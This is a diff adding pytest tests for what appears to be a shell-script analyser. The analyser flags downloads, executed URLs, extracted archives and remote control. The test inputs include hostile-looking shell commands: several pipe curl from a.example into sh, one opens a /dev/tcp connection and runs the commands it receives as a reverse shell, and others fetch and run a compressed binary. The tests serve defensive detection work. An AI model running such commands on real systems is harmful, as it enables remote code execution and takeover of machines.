@@ -479,3 +479,72 @@ def test_what_follows_a_possible_return_depends_on_it():
     )
     found = {event.url[-3:]: "maybe" in event.flags for event in pick(sh(code), "download")}
     assert found == {"zst": True, "tgz": True, "e/y": False}
+
+
+@pytest.mark.parametrize(
+    "line",
+    [
+        "f() { for x do echo $x; done; }",
+        'if [[ "$v" =~ "git version "([^ ]*).* ]]; then true; fi',
+        "case $a in \\\"*) b=${b#*\\'} ;; esac",
+        'if [ "$a" \\> "$b" ]; then true; elif [ "$a" \'<\' "$b" ]; then true; fi',
+        "if echo a | grep -q 404$; then true; fi; x=$(grep a$)",
+        "[ \\( a = b \\) -o c = c ] && true",
+    ],
+)
+def test_what_the_grammar_refuses_and_a_shell_accepts(line):
+    events = sh(f"g() {{\n{line}\n}}\ng\ncurl https://a.example/x | sh")
+    assert urls(events, "execute") == ["https://a.example/x"]
+    assert not gaps(events)
+
+
+def test_a_connection_opened_in_both_directions():
+    assert "remote_control" in acts(sh("exec 5<>/dev/tcp/a.example/80\ncat <&5 | while read l; do $l >&5; done"))
+
+
+def test_a_file_that_cannot_be_read_says_so():
+    events = sh("curl https://a.example/x -o x\nif then ((( fi ]] }\n./x")
+    assert "unreadable_part" in gaps(events)
+
+
+@pytest.mark.parametrize(
+    ("condition", "followed"),
+    [('-z "" -a -n a', True), ('-n "" -o -n a', True), ('-n "" -a -n a', False), ("-n a -o -n b -o -n c", True)],
+)
+def test_conditions_joined_the_old_way(condition, followed):
+    event = pick(sh(f"if [ {condition} ]; then curl https://a.example/x; fi"), "download")[0]
+    assert ("elsewhere" not in event.flags) == followed
+
+
+def test_a_function_with_the_name_of_a_program():
+    code = 'curl () { command curl -fL "$@"; }\ncurl "https://a.example/x" > /tmp/x.tgz\ntar -xzf /tmp/x.tgz -C /opt'
+    events = sh(code)
+    assert (urls(events), urls(events, "extract")) == (["https://a.example/x"], ["https://a.example/x"])
+
+
+@pytest.mark.parametrize(
+    "code",
+    [
+        "r=$(curl -s -w 'STATUS:%{http_code}' https://a.example/v)\nc=$(echo \"$r\" | tr -d '\\n' | sed -e 's/.*STATUS://')\n"
+        "v=$(echo \"$r\" | sed -e 's/STATUS:.*//')\nif [ \"$c\" != 200 ]; then exit 1; fi",
+        "c=$(curl -s -o /tmp/v -w '%{http_code}' https://a.example/v)\nif [ \"$c\" != 200 ]; then exit 1; fi\nv=$(cat /tmp/v)",
+        "f=$(curl -s -o /tmp/v --write-out '%{filename_effective}' https://a.example/v)\nv=$(cat $f)",
+        "g() { eval \"$1='$2'\"; }\ng v \"$(curl https://a.example/v)\"\ng w \"$(unknown)\"",
+        "v=$(curl https://a.example/v | awk 'NR==1{print $1}')",
+    ],
+)
+def test_what_curl_says_about_the_answer(code):
+    events = sh(code + "\ncurl https://a.example/$v/x | sh", {"https://a.example/v": "v3\n"})
+    event = pick(events, "execute")[0]
+    assert (event.url, "elsewhere" in event.flags, gaps(events)) == ("https://a.example/v3/x", False, [])
+
+
+@pytest.mark.parametrize(
+    "code",
+    ["gunzip /tmp/x.gz", "gzip -d /tmp/x.gz", "gunzip -c /tmp/x.gz > /tmp/x", "zstd -d /tmp/x.gz -o /tmp/x",
+     "tar -xOf /tmp/x.gz bin/x > /tmp/x"],
+)  # fmt: skip
+def test_a_compressed_program(code):
+    events = sh(f"curl -o /tmp/x.gz https://a.example/x.gz\n{code}\nchmod +x /tmp/x\n/tmp/x")
+    assert urls(events, "execute") == ["https://a.example/x.gz"]
+    assert not gaps(events)
